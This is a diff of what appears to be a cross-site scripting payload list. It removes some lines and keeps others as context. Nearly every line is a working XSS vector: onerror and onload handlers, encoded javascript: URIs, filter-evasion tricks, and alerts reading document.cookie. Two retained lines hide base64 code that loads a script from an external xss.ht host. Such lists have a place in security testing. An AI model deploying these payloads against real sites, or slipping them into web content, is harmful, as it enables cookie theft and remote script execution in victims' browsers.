@@ -1,20 +1,4 @@
 
-1'"><img/src/onerror=.1|alert``>
-<svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
-<svg onload\r\n=$.globalEval("al"+"ert()");>
-<img src=x onerror="alert('Pop-up window via stored XSS');"
- "/></a></><img src=1.gif onerror=alert(1);>
-<IMG SRC="x" onerror="alert(document.domain)">
-<img src="x" onerror="alert(document.cookie)">
-<img src="1.gif" style="max-width:100%;">
-html += "<img src='/static/demos/GEECS" + name + ".jpg' />";
-<img src=x onerror="alert(document.cookie);"
-<img src='/static/demos/GEECS'><img src=x onerror=alert(/DOM-XSS/)>.jpg' />
-<a href=javas&#99;ript:alert(1)>click
-“><svg/onload=alert(document.domain)>”@x.y
-"><details open ontoggle=confirm()>
-#'><img src=x onerror=alert(/DOM-XSS/)>
-<audio src/onerror=alert(1)>
 <BODY ONLOAD=alert('XSS')>
 <img src="https://www.w3schools.com/images/w3schools_green.jpg" alt="W3Schools.com">
 <embed src=//14.rs> —
@@ -101,9 +85,4 @@ ABC<script>alert(1)</script><img src=1 onerror=alert(2)>
 "><input onfocus=eval(atob(this.id)) id=dmFyIGE9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgic2NyaXB0Iik7YS5zcmM9Imh0dHBzOi8vc3liM3JkY29tLnhzcy5odCI7ZG9jdW1lbnQuYm9keS5hcHBlbmRDaGlsZChhKTs&#61; autofocus>
 "><video><source onerror=eval(atob(this.id)) id=dmFyIGE9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgic2NyaXB0Iik7YS5zcmM9Imh0dHBzOi8vc3liM3JkY29tLnhzcy5odCI7ZG9jdW1lbnQuYm9keS5hcHBlbmRDaGlsZChhKTs&#61;>
 jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
-<a href="javascript&colon;alert&lpar;document&period;domain&rpar;">Click Here</a>
-<img src=x style=font:\u0022'/{/onerror=alert(document.cookie)//>
-<img src=\"x\" style='font:\"'/{/onerror=alert(document.cookie)//'>
-<a style=font:\u0022'href=javascript:alert(document.cookie)//>aaa</a>
-<a style='font: \"'href=javascript:alert(document.cookie)//;'>aaa</a>
-<p><img src=x style=font
+<a 
